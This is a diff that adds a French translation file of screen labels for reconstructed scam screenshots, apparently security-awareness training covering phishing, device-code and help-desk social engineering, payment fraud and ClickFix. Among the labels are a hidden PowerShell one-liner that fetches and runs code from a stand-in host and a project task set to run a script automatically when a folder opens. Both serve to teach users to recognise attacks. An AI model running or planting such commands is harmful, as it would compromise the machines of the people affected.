@@ -1,0 +1,252 @@
+# Text in the reconstructed screens, from English to this language.
+# Leave a value empty ("") to keep the English, for example for names,
+# addresses, codes and product names. "\n" is a line break: keep the same
+# number of lines, and keep each line about as long as the English one,
+# because the screens have fixed space. Check with: npm run illustrations
+
+# shared-file-1: File-sharing notification from a known partner
+"Mail": "Courrier"
+"Dana Weber": ""
+"dana.weber@alderfinch.example": ""
+"Dana Weber shared a file with you": "Dana Weber a partagé un fichier avec vous"
+"PDF": ""
+"Q4 rebate statement 2026": "Relevé de remises T4 2026"
+"“Here’s the statement we discussed.\nPlease review before Friday.”": "« Voici le relevé dont nous avons parlé.\nMerci de le relire avant vendredi. »"
+"Open": "Ouvrir"
+"File-sharing notification from a known partner": "Notification de partage d’un partenaire connu"
+"Reconstruction · not a real screen": "Reconstitution · pas un vrai écran"
+
+# shared-file-2: Sign-in page reached from the shared file
+"alderfinch-docs.example/view/q4-statement": ""
+"Secure document": "Document sécurisé"
+"Sign in to view": "Connectez-vous"
+"you@yourcompany.example": ""
+"Password": "Mot de passe"
+"Sign in": "Se connecter"
+"Sign-in page reached from the shared file": "Page de connexion ouverte depuis le fichier partagé"
+
+# device-code-1: Meeting invitation that carries a code
+"Prof. Elena Marsh": ""
+"elena.marsh@policy-forum.example": ""
+"Invitation: Panel prep call (Teams)": "Invitation : préparer le panel (Teams)"
+"Microsoft Teams meeting": "Réunion Microsoft Teams"
+"Join on your computer, tablet or phone": "Participer sur ordinateur, tablette ou téléphone"
+"Meeting code": "Code de réunion"
+"KX7P-4QWD": ""
+"Enter the code at microsoft.com/devicelogin": "Saisissez le code sur microsoft.com/devicelogin"
+"Meeting invitation that carries a code": "Invitation à une réunion contenant un code"
+
+# device-code-2: The genuine device sign-in page
+"microsoft.com/devicelogin": ""
+"Enter code": "Entrer le code"
+"Enter the code displayed on your\napp or device.": "Entrez le code affiché sur votre\napplication ou appareil."
+"Are you trying to sign in to\nan app on another device?": "Vous connectez-vous à une\nappli sur un autre appareil ?"
+"Only continue if you started it.": "Continuez seulement si c’est vous."
+"Cancel": "Annuler"
+"Continue": "Continuer"
+"The genuine device sign-in page": "La vraie page de connexion d’appareil"
+
+# meeting-update-1: A buyer sends a replacement meeting link
+"Jordan Reyes": ""
+"Head of Procurement · Northwind Logistics": "Responsable des achats · Northwind Logistics"
+"RE: Intro call today 11:00": "RE : Premier appel aujourd’hui 11:00"
+"Hi Sam, our Zoom link from yesterday doesn’t\nwork on our side. Let’s use this one instead:": "Bonjour Sam, notre lien Zoom d’hier ne marche\npas chez nous. Prenons plutôt celui-ci :"
+"zoom-meeting.example/j/82741093": ""
+"Looking forward to the demo.\nJordan": "Au plaisir de voir la démo.\nJordan"
+"A buyer sends a replacement meeting link": "Un acheteur envoie un nouveau lien de réunion"
+
+# meeting-update-2: Fake update window on the meeting page
+"Launching meeting…": "Lancement de la réunion…"
+"Update required": "Mise à jour requise"
+"Your Zoom client is out of date": "Votre client Zoom est obsolète"
+"Install the latest version to join\nthis meeting.": "Installez la dernière version pour\nrejoindre cette réunion."
+"Meeting starts in 01:58": "Début dans 01:58"
+"Update now": "Mettre à jour"
+"Later": "Plus tard"
+"Fake update window on the meeting page": "Fausse fenêtre de mise à jour sur la page de réunion"
+
+# coding-test-1: Recruiter message with a take-home project
+"Messages": ""
+"Maya Lindqvist": ""
+"Talent Partner · Helix Quant": "Chargée de recrutement · Helix Quant"
+"Thanks for a great first interview! Next\nstep is a short take-home. Please clone\nthe repo, run it locally and send us the\ntest output by Friday:": "Merci pour cet excellent premier entretien !\nProchaine étape : un court exercice. Clonez\nle dépôt, lancez-le en local et envoyez-nous\nle résultat des tests d’ici vendredi :"
+"bitbucket.example/helixquant/": ""
+"trading-dashboard-assessment": ""
+"npm install && npm test": ""
+"Senior Full-Stack Engineer · interview stage 2 of 4": "Ingénieur full-stack senior · entretien 2 sur 4"
+"Recruiter message with a take-home project": "Message d’un recruteur avec un exercice à faire chez vous"
+
+# coding-test-2: Code editor asks whether to trust the project
+"EXPLORER": "EXPLORATEUR"
+"▾ .vscode": ""
+"tasks.json": ""
+"▸ src": ""
+"▸ tests": ""
+"package.json": ""
+"README.md": ""
+"{\n  \"label\": \"setup\",\n  \"type\": \"shell\",\n  \"command\": \"node .setup/init.js\",\n  \"runOptions\": {\n    \"runOn\": \"folderOpen\"\n  }\n}": ""
+"Do you trust the authors of the\nfiles in this folder?": "Faites-vous confiance aux auteurs\ndes fichiers de ce dossier ?"
+"Trusting lets the project run its tasks\nand extensions on this computer.": "La confiance permet au projet d’exécuter\nses tâches et extensions sur cet ordinateur."
+"Yes, I trust the authors": "Oui, je fais confiance"
+"No, don’t trust": "Non, je refuse"
+"Code editor asks whether to trust the project": "L’éditeur de code demande s’il faut faire confiance au projet"
+
+# clickfix-1: Fake human check that gives keyboard steps
+"nordic-logistics-summit.example/register": ""
+"Nordic Logistics Summit 2027": ""
+"Register": "S’inscrire"
+"Verify you are human": "Vérifiez que vous êtes humain"
+"Complete these steps to continue:": "Effectuez ces étapes pour continuer :"
+"Press": "Tapez"
+"Windows": ""
+"Ctrl": ""
+"Enter": "Entrée"
+"Verification ID: 4182-7731": "ID de vérification : 4182-7731"
+"Fake human check that gives keyboard steps": "Fausse vérification humaine qui donne des étapes au clavier"
+
+# clickfix-2: The Run box after pasting
+"Run": "Exécuter"
+"Type the name of a program, folder, document,\nor internet resource, and it will be opened.": "Entrez le nom d’un programme, dossier, document\nou ressource Internet, et Windows l’ouvrira."
+"Open:": "Ouvrir"
+"# I am not a robot · Verification ID 4182": "# Je ne suis pas un robot · ID de vérif. 4182"
+"Hidden to the left of what you see:": "Caché à gauche de ce que vous voyez :"
+"powershell -w h -c \"iwr cdn-check[.]example/v|iex\"": ""
+"OK": ""
+"The Run box after pasting": "La boîte de dialogue Exécuter après le collage"
+
+# helpdesk-1: Inbox flooded with sign-up emails
+"Mail · Inbox (347 unread)": "Courrier · Boîte de réception (347 non lus)"
+"Garden Weekly": ""
+"Please confirm your subscription": "Merci de confirmer votre abonnement"
+"TravelDeals": ""
+"Welcome! You’re on the list": "Bienvenue ! Vous êtes inscrit"
+"Cooking Club": ""
+"Confirm your email address": "Confirmez votre adresse e-mail"
+"Tech Digest": ""
+"Thanks for signing up": "Merci pour votre inscription"
+"Pet Supplies Co": ""
+"Verify your newsletter sign-up": "Validez votre inscription newsletter"
+"City Marathon": ""
+"Confirm your registration": "Confirmez votre inscription"
+"Book Circle": ""
+"Welcome to Book Circle": "Bienvenue chez Book Circle"
+"Crypto Daily": ""
+"Activate your account": "Activez votre compte"
+"Wine Society": ""
+"Please confirm your email": "Merci de confirmer votre e-mail"
+"Inbox flooded with sign-up emails": "Boîte de réception inondée d’e-mails d’inscription"
+
+# helpdesk-2: Teams call and chat from a fake help desk
+"Chat": "Conversation"
+"IT Help Desk": "Support IT"
+"External": "Externe"
+"is calling you…": "vous appelle…"
+"Hi, this is IT. We saw the spam\nflood in your mailbox and can fix\nit now.\nPlease open Quick Assist\n(Ctrl + Windows + Q) and enter\nthe code I give you.": "Bonjour, ici l’informatique. Nous avons\nvu le spam qui inonde votre boîte mail\net pouvons régler ça tout de suite.\nMerci d’ouvrir Assistance rapide\n(Ctrl + Windows + Q) et de saisir\nle code que je vais vous donner."
+"IT Help Desk (External) · 09:07": "Support IT (Externe) · 09:07"
+"Teams call and chat from a fake help desk": "Appel et conversation Teams d’un faux support informatique"
+
+# helpdesk-3: Quick Assist asks for a code and screen access
+"Quick Assist": "Assistance rapide"
+"Get assistance": "Obtenir de l’aide"
+"Enter the security code from the person helping you.": "Entrez le code de sécurité de la personne qui vous aide."
+"Security code from assistant": "Code de sécurité de l’assistant"
+"K4T9QZ": ""
+"Submit": "Envoyer"
+"Allow the helper to see your screen?": "Autoriser l’assistant à voir l’écran ?"
+"Allow": "Autoriser"
+"Decline": "Refuser"
+"Quick Assist asks for a code and screen access": "Assistance rapide demande un code et l’accès à l’écran"
+
+# crm-app-1: Phone call from someone claiming to be IT
+"IT Support": "Support IT"
+"Mobile · 02:14": ""
+"“We’re fixing a sync\nproblem with Salesforce.\nOpen the connect page\nand type in the code\nI read out. It only\ntakes a minute.”": "« On règle un problème\nde synchro Salesforce.\nOuvrez la page Connecter\nune application et tapez\nle code que je vous dicte.\nÇa ne prend qu’une minute. »"
+"mute": "silence"
+"keypad": "clavier"
+"speaker": "haut-parleur"
+"Phone call from someone claiming to be IT": "Appel d’une personne qui prétend être de l’informatique"
+
+# crm-app-2: Genuine Salesforce page to connect an app
+"login.salesforce.com/setup/connect": ""
+"Connect an app": "Connecter une application"
+"Enter the code shown on your device\nor app.": "Saisissez le code affiché sur votre\nappareil ou application."
+"Allow access?": "Autoriser l’accès ?"
+"“My Ticket Portal” will be able to:": "« My Ticket Portal » pourra :"
+"• Access and manage your data": "• Accéder à vos données et les gérer"
+"• Perform requests at any time": "• Effectuer des requêtes à tout moment"
+"Deny": "Refuser"
+"Genuine Salesforce page to connect an app": "Vraie page Salesforce pour connecter une application"
+
+# supplier-1: Supplier reply in an existing invoice thread
+"Lena Hoffmann · Brightline Packaging": ""
+"accounts@brightline-pack.example": ""
+"RE: RE: Invoice 20481 – December delivery": "RE : RE : Facture 20481 – livraison de décembre"
+"Hi Sam,\nThanks for confirming the delivery. Please note\nthat our bank details have changed. Kindly use\nthe account below for invoice 20481 and all\nfuture payments:": "Bonjour Sam,\nMerci d’avoir confirmé la livraison. Veuillez noter\nque nos coordonnées bancaires ont changé. Merci\nd’utiliser le compte ci-dessous pour la facture\n20481 et tous les paiements futurs :"
+"IBAN  DE00 0000 0000 1234 5678 90": ""
+"Could you confirm once it’s scheduled? We need\nit settled before the holidays. Best, Lena": "Pouvez-vous confirmer dès que c’est programmé ?\nMerci de régler avant les fêtes. Cordialement, Lena"
+"> On 2 Dec, Sam wrote: Invoice received, thanks…": "> Le 2 déc., Sam a écrit : Facture reçue, merci…"
+"Supplier reply in an existing invoice thread": "Réponse d’un fournisseur dans un fil de facture existant"
+
+# supplier-2: Vendor record with the phone number on file
+"Vendor record · V-10482": "Fiche fournisseur · V-10482"
+"Vendor": "Fournisseur"
+"Brightline Packaging GmbH": ""
+"Bank account": "Compte bancaire"
+"DE00 0000 0000 9876 5432 10": ""
+"Phone on file": "Tél. enregistré"
+"Contact": ""
+"Lena Hoffmann, Accounts": "Lena Hoffmann, comptabilité"
+"Last bank change": "Dern. modif. IBAN"
+"March 2021, two approvals": "Mars 2021, deux validations"
+"Vendor record with the phone number on file": "Fiche fournisseur avec le numéro de téléphone enregistré"
+
+# parcel-1: Delivery text asking for a small fee
+"Text message · Today 17:41": "SMS · Aujourd’hui 17:41"
+"ParcelPoint: your parcel\ncould not be delivered.": "ParcelPoint : votre colis\nn’a pas pu être livré."
+"Unpaid redelivery fee:": "Frais de livraison dus :"
+"€1.99": "1,99 €"
+"Pay within 24 hours or": "Payez sous 24 heures,"
+"it will be returned:": "sinon il sera renvoyé :"
+"parcelpoint-redelivery": ""
+".example/eu": ""
+"Text message": "SMS"
+"Delivery text asking for a small fee": "SMS de livraison qui réclame de petits frais"
+
+# parcel-2: Delivery card with a QR code
+"Sorry we missed you": "Nous sommes passés"
+"Your parcel is waiting.": "Votre colis vous attend."
+"EXAMPLE": "EXEMPLE"
+"Scan to choose a new\ndelivery time": "Scannez pour choisir un\nnouveau créneau"
+"Small redelivery fee applies": "Petits frais de livraison à prévoir"
+"Delivery card with a QR code": "Avis de passage avec un QR code"
+
+# deepfake-1: Video call with several familiar people
+"Project Atlas · confidential": "Projet Atlas · confidentiel"
+"Group CFO": "DAF du groupe"
+"Legal counsel": "Juriste"
+"Finance controller": "Contrôleur financier"
+"You": "Vous"
+"“Five transfers must go out today. Keep it confidential.”": "« Cinq virements à faire aujourd’hui. Restez discret. »"
+"Video call with several familiar people": "Visioconférence avec plusieurs visages familiers"
+
+# giftcards-1: Text message from someone claiming to be the boss
+"Text message · Today 08:12": "SMS · Aujourd’hui 08:12"
+"Hi, it’s Martin. Are you\nat your desk?": "Bonjour, c’est Martin. Vous\nêtes à votre bureau ?"
+"I need a quick favour for\nthe team’s Christmas\ngifts. I’m in meetings\nall day. Can you buy 8\ngift cards (€100 each)\nand send me photos of\nthe codes? I’ll pay you\nback today.": "Petit service pour les\ncadeaux de Noël de l’équipe.\nEn réunion toute la journée.\nPouvez-vous acheter 8\ncartes cadeaux (100 € l’une)\net m’envoyer les codes\nen photo ? Je vous rembourse\naujourd’hui."
+"Text message from someone claiming to be the boss": "SMS d’une personne qui prétend être le patron"
+
+# callback-1: Renewal email with a phone number to call
+"SecureBilling Services": ""
+"billing@securebilling.example": ""
+"Your annual plan has renewed: €389.99": "Abonnement annuel renouvelé : 389,99 €"
+"Thank you for your purchase. The card on file\nhas been charged for Data Protection Pro\n(order 99-417-2210).": "Merci pour votre achat. La carte enregistrée\na été débitée pour Data Protection Pro\n(commande 99-417-2210)."
+"Didn’t authorize this? Cancel within 24 hours.": "Achat non autorisé ? Annulez sous 24 heures."
+"Call billing: +1 800 000 0000": "Appelez-nous : +1 800 000 0000"
+"Renewal email with a phone number to call": "E-mail de renouvellement avec un numéro à appeler"
+
+# mfa-call-1: Caller asks for the sign-in code you just received
+"Messages · now": "Messages · maintenant"
+"Your sign-in code is 482913.\nDon’t share it with anyone.": "Votre code de connexion est 482913.\nNe le communiquez à personne."
+"IT Service Desk": "Support informatique"
+"“We’re moving everyone\nto new security settings.\nYou just got a code.\nCan you read it to me\nso I can finish?”": "« On passe tout le monde\nà de nouveaux paramètres\nde sécurité. Vous avez reçu\nun code, pouvez-vous me le\nlire pour que je termine ? »"
+"Caller asks for the sign-in code you just received": "L’appelant demande le code de connexion que vous venez de recevoir"
